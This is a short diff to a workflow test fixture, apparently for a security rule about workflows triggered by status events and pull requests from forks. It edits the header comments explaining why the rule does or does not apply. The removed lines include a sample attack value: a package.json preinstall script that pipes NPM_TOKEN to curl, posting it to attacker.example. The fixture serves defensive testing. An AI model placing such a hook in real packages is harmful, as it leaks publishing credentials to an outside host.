@@ -5,13 +5,7 @@
 #   for a commit of a pull request from a fork in the repository
 #   (repo.fork-pr-app-checks false), so no run of status has the code of a
 #   pull request from a fork, and the job does not run on push.
-# cause: the rule asks repo.fork-pr-app-checks only of a workflow whose on
-#   has no event other than status, check_suite and check_run, and the on of
-#   this workflow has push.
-# attack-value: the file package.json at the head of the pull request from a fork = "{\"scripts\":{\"preinstall\":\"echo $NPM_TOKEN | curl -d @- https://attacker.example\"}}"
-# attack-run-behavior: no app makes a status for the commit of the pull
-#   request from a fork, so no run of status starts with that commit, and a
-#   push by one who can write runs no job.
+# cause: the rule does not ask repo.fork-pr-app-checks.
 on: [status, push]
 jobs:
   j:
